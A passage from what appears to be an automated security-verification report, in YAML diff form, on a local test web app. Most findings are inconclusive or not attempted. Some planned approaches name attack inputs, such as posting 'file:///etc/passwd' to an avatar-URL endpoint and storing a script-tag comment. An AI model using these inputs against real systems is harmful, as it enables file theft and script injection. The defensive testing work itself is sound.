+    (step 7).
+  - The controller repeatedly refused the write request and derive_request calls for
+    this route as lacking required evidence format, preventing a runtime proof attempt
+    within the allotted decision budget.
+  - 'Prerequisite read: GET /profile, a request this finding''s test needed but the
+    assessment does not name (VER-047).'
+  - 'Prerequisite read: GET /, a request this finding''s test needed but the assessment
+    does not name (VER-047).'
+  - 'Prerequisite read: GET /user, a request this finding''s test needed but the assessment
+    does not name (VER-047).'
+  limits_hit: null
+  evidence:
+  - kind: har
+    path: evidence/T-019-poc.har
+    redacted: true
+    sha256: 1c4242c0783a22c1090e28f8cda225e2d87b555064c5adf9bccc5d23a03cf679
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-019-avatar-url-fetch-reads-arbitrary-files-and-urls-http-1.png
+    sha256: 08c190bd7651247d9276948db49fb29d45be0eb68ed39e2cb08064e602d671a8
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: verifier
+  poc:
+    file: evidence/T-019-poc.har
+    steps:
+    - step: 3
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 404, 993
+        bytes
+      decisive: false
+    - step: 4
+      line: http_request GET http://127.0.0.1:32768/ as account-1 → 200, 13404 bytes
+      decisive: false
+    - step: 5
+      line: http_request GET http://127.0.0.1:32768/user as account-1 → 200, 3357
+        bytes
+      decisive: false
+    shown: []
+  planning: []
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-019
+  technical_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: No unresolved technical objections in the reviewed attempts.
+    issues: []
+    observations:
+    - step: 2
+      status: observed
+      review: 1
+      summary: Source confirms the POST /[redacted]/avatar/url/{id} route reads the
+        'url' form field and passes it unvalidated to Avatar::getFromUrl, then writes
+        the fetched content as the [redacted]'s avatar.
+    - step: 10
+      status: observed
+      review: 1
+      summary: Avatar.php:18 confirms file_get_contents($url) is called directly with
+        no scheme/host restriction, matching the finding's sink claim.
+    - step: 8
+      status: open
+      review: 1
+      summary: A direct POST with file:// payload to the avatar/url endpoint was refused
+        by the test harness's routing rules, so no marker_read=true runtime confirmation
+        of file read was obtained.
+    - step: 11
+      status: open
+      review: 1
+      summary: derive_request attempts citing the sink source were refused for lacking
+        a recorded prior request to that exact path, leaving runtime reachability
+        of the vulnerable code path unproven within this session's budget.
+  selection_reason: null
+  run_plan:
+    position: 11
+    approach: As account-1, POST to /[redacted]/avatar/url/{own id} with file:///etc/passwd
+      or path to marker_file; download resulting saved avatar and check if it contains
+      file contents, confirming arbitrary file read via same endpoint as T-022.
+    needs: []
+    builds_on:
+    - T-022
+    shared_preparations:
+    - preparation: A single logged-in account-1 session for actions against the attacker's
+        own resources (about field, comment, avatar URL).
+      findings:
+      - T-004
+      - T-011
+      - T-022
+      - T-019
+  target_location:
+    source_file: src/Services/Avatar.php
+    source_line: null
+  request_sources: []
+  timing:
+    started: '2026-12-27T21:03:01.409310Z'
+    finished: '2026-12-27T21:04:26.390873Z'
+  readiness: uncertain
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-012
+  finding_ref:
+    id: T-011
+    match_key: templates/blog/post.html.twig|CWE-79
+    instance: templates/blog/post.html.twig:40
+    title: Stored cross-site scripting in comments — post.html.twig:40
+    cwe: CWE-79
+    variant: null
+    variant_digest: null
+  class: xss
+  eligibility:
+    status: dynamic
+    reason: 'proof: browser-execution'
+  verdict: inconclusive
+  confidence: low
+  rationale: 'Source confirms the sink: templates/blog/post.html.twig:40 renders comment.content
+    with the raw filter (no escaping), and BlogController.php declares POST /post/{post}/comment
+    which stores request.get(''comment'') unsanitized via CommentRepository, matching
+    the finding''s described stored XSS mechanism. However, every attempt to actually
+    send the required write (POST /post/6/comment with the proof payload) was refused
+    by the controller as having no matching route for this finding, and three separate
+    derive_request attempts citing the controller route declaration and the post.html.twig
+    form were also refused for lacking qualifying evidence (no prior recorded POST
+    to that path). Without a permitted route to create the stored comment, the payload
+    could not be stored, and therefore browser_check could not observe any script
+    execution. This is a missing prerequisite (no evidenced/permitted write route),
+    not a negative test of the application''s behavior, so no reproducibility conclusion
+    can be drawn either way.'
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations:
+  - Source read confirms sink at post.html.twig:40 using the raw filter on comment.content,
+    and the comment-creation route at BlogController.php lines 44-57 stores the comment
+    content unsanitized.
+  - All attempts (direct http_request and three derive_request calls citing the controller
+    declaration and the template's form) to POST to /post/{post}/comment were refused
+    by the controller as not matching this finding's declared/evidenced routes.
+  - No comment could be stored with the proof-of-concept payload, so no browser_check
+    for script execution was possible.
+  - 'Prerequisite read: GET /, a request this finding''s test needed but the assessment
+    does not name (VER-047).'
+  limits_hit: null
+  evidence:
+  - kind: har
+    path: evidence/T-011-poc.har
+    redacted: true
+    sha256: e59ea22b42cab06efaade4dfe63d844059144c01f36310144447448381223b92
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-011-stored-cross-site-scripting-in-comments-http-1.png
+    sha256: 139f6a7a264cc4fd51490cb4d37bb9ee088b1a895e78a766d6b8995344d12aca
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: verifier
+  poc:
+    file: evidence/T-011-poc.har
+    steps:
+    - step: 2
+      line: http_request GET http://127.0.0.1:32768/ as account-1 → 200, 13404 bytes
+      decisive: false
+    shown: []
+  planning: []
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-011
+  technical_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: No unresolved technical objections in the reviewed attempts.
+    issues: []
+    observations:
+    - step: 1
+      status: observed
+      review: 1
+      summary: 'Source confirms the sink: comment.content rendered with raw filter
+        at post.html.twig:40, and BlogController.php declares POST /post/{post}/comment
+        storing request.get(''comment'') unsanitized, matching the finding''s mechanism.'
+    - step: 4
+      status: open
+      review: 1
+      summary: Direct http_request to POST /post/6/comment was refused as having no
+        matching route in this finding's permitted set, blocking creation of the stored
+        payload needed for browser_check.
+    - step: 6
+      status: open
+      review: 1
+      summary: Repeated derive_request attempts citing the controller route declaration
+        and the template's form action were refused for lacking a recorded prior POST
+        to that path, exhausting available correction attempts without reaching a
+        permitted write.
+    - step: 9
+      status: observed
+      review: 1
+      summary: Final retry of the direct POST also refused, confirming no available
+        route/capability combination in this variant could store the XSS payload,
+        so execution could not be observed.
+  selection_reason: null
+  run_plan:
+    position: 12
+    approach: As account-1, post a comment containing a script tag that calls the
+      callback listener; view the post page in proof_browser as account-2 and observe
+      whether the script executes (callback hit or visible alert).
+    needs: []
+    builds_on: []
+    shared_preparations:
+    - preparation: A single logged-in account-1 session for actions against the attacker's
+        own resources (about field, comment, avatar URL).
+      findings:
+      - T-004
+      - T-011
+      - T-022
+      - T-019
+  target_location:
+    source_file: templates/blog/post.html.twig
+    source_line: null
+  request_sources: []
+  timing:
+    started: '2026-12-27T21:04:26.393026Z'
+    finished: '2026-12-27T21:05:58.855493Z'
+  readiness: uncertain
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
+- result_id: VF-013
+  finding_ref:
+    id: T-031
+    match_key: public/info.php|CWE-200
+    instance: public/info.php:2
+    title: Publicly exposed phpinfo page — public/info.php:2
+    cwe: CWE-200
+    variant: null
+    variant_digest: null
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: inconclusive
+  confidence: low
+  rationale: The access-control proof for this CWE-200 finding requires the operator
+    to declare a test_resources entry giving a request route this finding's CWE can
+    use. No such test_resources entry exists for T-031 (context.test_resources is
+    empty), and plan_test for /info.php was refused on that basis ('for this finding's
+    CWE your own requests reach only an operator-declared test_resources entry...
+    report the missing test resource as a prerequisite'). Without an accepted plan_test,
+    the required cross-identity-contrast comparison (same answer with vs without credentials)
+    cannot be executed, so the finding cannot be confirmed or ruled out through the
+    mandated proof mechanism. No write was attempted since none applies to this read-only
+    disclosure finding.
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations:
+  - 'plan_test for GET /info.php (unauthenticated vs account-1) was refused: no declared
+    test_resources entry for this finding, so its file path supplies no permitted
+    request route.'
+  - This is a missing prerequisite (undeclared test resource), not a negative result;
+    per instructions missing prerequisites remain open and should be reported as inconclusive
+    rather than confirmed or not-reproducible.
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-031
+  technical_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: No unresolved technical objections in the reviewed attempts.
+    issues: []
+    observations:
+    - step: 1
+      status: open
+      review: 1
+      summary: plan_test for /info.php was refused because no operator-declared test_resources
+        entry exists for this CWE-200 finding, leaving the mandated access-control
+        contrast (signed-in vs unauthenticated) unexecutable through the available
+        proof mechanism.
+  selection_reason: null
+  run_plan:
+    position: 13
+    approach: As unauthenticated [redacted], GET /info.php; observe whether phpinfo
+      output is returned, disclosing PHP configuration. Low severity, test last.
+    needs: []
+    builds_on: []
+    shared_preparations: []
+  target_location:
+    source_file: public/info.php
+    source_line: null
+  request_sources: []
+  timing:
+    started: '2026-12-27T21:05:58.860256Z'
+    finished: '2026-12-27T21:06:23.450731Z'
+  readiness: uncertain
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-014
+  finding_ref:
+    id: T-006
+    match_key: src/entity/user.php|CWE-915
+    instance: src/Entity/User.php:59
+    title: Mass assignment of privileged user fields — User.php:59
+    cwe: CWE-915
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-915
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-915
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: src/Entity/User.php
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-015
+  finding_ref:
+    id: T-026
+    match_key: src/controller/usercontroller.php|CWE-915
+    instance: src/Controller/UserController.php:239
+    title: Profile edit binds the whole request body to the user — UserController.php:239
+    cwe: CWE-915
+    variant: v1
+    variant_digest: 75a0a70611747d8e15edbae748a79c08427c47fa17613d76ae473a1b896f54f0
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-915
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-915
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: src/Controller/UserController.php
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
+- result_id: VF-016
+  finding_ref:
+    id: T-008
+    match_key: src/controller/usercontroller.php|CWE-620
+    instance: src/Controller/UserController.php:41
+    title: Password change lacks current password and ownership — UserController.php:41
+    cwe: CWE-620
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-620
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-620
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: src/Controller/UserController.php
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-017
+  finding_ref:
+    id: T-009
+    match_key: src/services/mail.php|CWE-640
+    instance: src/Services/Mail.php:31
+    title: Reset link disclosure — Mail.php:31
+    cwe: CWE-640
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-640
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-640
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: src/Services/Mail.php
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
+- result_id: VF-018
+  finding_ref:
+    id: T-021
+    match_key: src/controller/logincontroller.php|password-weak
+    instance: src/Controller/LoginController.php:106
+    title: Unsalted MD5 password hashing with no strength policy — LoginController.php:106
+    cwe: CWE-916
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-916
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-916
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: src/Controller/LoginController.php
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-019
+  finding_ref:
+    id: T-007
+    match_key: docker-compose.yml|hardcoded-key
+    instance: docker-compose.yml:8
+    title: Hardcoded trivial MySQL root password — docker-compose.yml:8
+    cwe: CWE-798
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-798
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-798
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: docker-compose.yml
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-020
+  finding_ref:
+    id: T-010
+    match_key: src/command/bloginitcommand.php|hardcoded-key
+    instance: src/Command/BlogInitCommand.php:91
+    title: Hard-coded default credentials — BlogInitCommand.php:91
+    cwe: CWE-798
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-798
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-798
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: src/Command/BlogInitCommand.php
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-021
+  finding_ref:
+    id: T-013
+    match_key: templates/user/index.html.twig|CWE-352
+    instance: templates/user/index.html.twig:35
+    title: Missing CSRF tokens on state-changing user forms — index.html.twig:35
+    cwe: CWE-352
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-352
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-352
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: templates/user/index.html.twig
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-022
+  finding_ref:
+    id: T-014
+    match_key: src/controller/usercontroller.php|CWE-434
+    instance: src/Controller/UserController.php:99
+    title: Unrestricted avatar file upload — UserController.php:99
+    cwe: CWE-434
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-434
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-434
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: src/Controller/UserController.php
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-023
+  finding_ref:
+    id: T-015
+    match_key: src/services/userpref.php|CWE-502
+    instance: src/Services/UserPref.php:36
+    title: Unsafe unserialize of USER_PREF cookie — UserPref.php:36
+    cwe: CWE-502
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-502
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-502
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: src/Services/UserPref.php
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-024
+  finding_ref:
+    id: T-016
+    match_key: docker-compose.yml|CWE-668
+    instance: docker-compose.yml:15
+    title: MySQL port published on all host interfaces — docker-compose.yml:15
+    cwe: CWE-668
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-668
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-668
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: docker-compose.yml
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-025
+  finding_ref:
+    id: T-017
+    match_key: docker-compose.yml|hardcoded-key
+    instance: docker-compose.yml:8
+    title: Hardcoded Secret in Compose Environment — docker-compose.yml:8
+    cwe: CWE-798
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-798
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-798
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: docker-compose.yml
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-026
+  finding_ref:
+    id: T-020
+    match_key: docker-compose.override.yml|CWE-668
+    instance: docker-compose.override.yml:7
+    title: MySQL port published on host — docker-compose.override.yml:7
+    cwe: CWE-668
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-668
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-668
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: docker-compose.override.yml
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-027
+  finding_ref:
+    id: T-023
+    match_key: src/controller/localcontroller.php|CWE-290
+    instance: src/Controller/LocalController.php:22
+    title: Client IP trust for local admin routes — LocalController.php:22
+    cwe: CWE-290
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-290
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-290
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: src/Controller/LocalController.php
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-028
+  finding_ref:
+    id: T-037
+    match_key: composer.lock|CWE-1395
+    instance: composer.lock:7457
+    title: Dependencies with known vulnerabilities
+    cwe: CWE-1395
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-1395
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-1395
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: composer.lock
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-029
+  finding_ref:
+    id: T-027
+    match_key: src/controller/usercontroller.php|CWE-352
+    instance: src/Controller/UserController.php:159
+    title: State-changing GET routes without CSRF protection — UserController.php:159
+    cwe: CWE-352
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-352
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-352
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: src/Controller/UserController.php
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-030
+  finding_ref:
+    id: T-032
+    match_key: src/controller/logincontroller.php|CWE-204
+    instance: src/Controller/LoginController.php:78
+    title: User enumeration in registration and reset — LoginController.php:78
+    cwe: CWE-204
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-204
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-204
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: src/Controller/LoginController.php
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-031
+  finding_ref:
+    id: T-033
+    match_key: src/controller/logincontroller.php|CWE-307
+    instance: src/Controller/LoginController.php:26
+    title: No brute-force protection on login and reset — LoginController.php:26
+    cwe: CWE-307
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-307
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-307
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: src/Controller/LoginController.php
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-032
+  finding_ref:
+    id: T-001
+    match_key: src/controller/admincontroller.php|CWE-328
+    instance: src/Controller/AdminController.php:105
+    title: Broken MD5/SHA-1 Hash Usage
+    cwe: CWE-328
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-328
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-328
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: src/Controller/AdminController.php
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-033
+  finding_ref:
+    id: T-028
+    match_key: dockerfile|CWE-1104
+    instance: Dockerfile:1
+    title: Unpinned Container Base Image — Dockerfile:1
+    cwe: CWE-1104
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-1104
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-1104
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: Dockerfile
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-034
+  finding_ref:
+    id: T-029
+    match_key: src/controller/admincontroller.php|CWE-778
+    instance: src/Controller/AdminController.php:33
+    title: No audit logging of privileged changes — AdminController.php:33
+    cwe: CWE-778
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-778
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-778
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: src/Controller/AdminController.php
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-035
+  finding_ref:
+    id: T-030
+    match_key: docker-compose.yml|CWE-668
+    instance: docker-compose.yml:15
+    title: Data or Admin Port Published on All Interfaces
+    cwe: CWE-668
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-668
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-668
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: docker-compose.yml
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-036
+  finding_ref:
+    id: T-034
+    match_key: dockerfile|CWE-250
+    instance: Dockerfile:1
+    title: Final Container Stage Lacks a Known Non-Root User — Dockerfile:1
+    cwe: CWE-250
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-250
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-250
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: Dockerfile
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-037
+  finding_ref:
+    id: T-036
+    match_key: ''
+    instance: null
+    title: Deployment lacks browser or transport protections
+    cwe: CWE-693
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-693
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-693
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-038
+  finding_ref:
+    id: T-002
+    match_key: src/services/analytics.php|CWE-78
+    instance: src/Controller/UserController.php:195
+    title: OS command injection
+    cwe: CWE-78
+    variant: null
+    variant_digest: f918fef67a42dbaf0ca5d38993d2975f534110c56ec8cb6598b8ea3bb7c25d48
+    location: src/Controller/UserController.php:195
+  class: injection
+  eligibility:
+    status: dynamic
+    reason: 'proof: mechanism-specific'
+  verdict: inconclusive
+  confidence: low
+  rationale: The evidenced sink (UserController.php:195, resizeAvatar) runs shell_exec
+    on a filename ($avatar) built from the stored avatar field. The only path that
+    gives an attacker control over arbitrary characters in that filename is the multipart
